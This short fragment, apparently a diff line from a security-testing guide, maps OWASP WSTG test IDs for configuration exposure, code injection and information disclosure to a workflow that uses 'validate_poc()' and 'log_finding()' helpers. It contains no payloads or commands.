+- **`wstg`** — WSTG-CONF-02/04 (config exposure), WSTG-INPV-13 (code injection), WSTG-ERRH-01 (information disclosure) govern; use `validate_poc()` and `log_finding()` per the standard workflow.
 
 ---
 
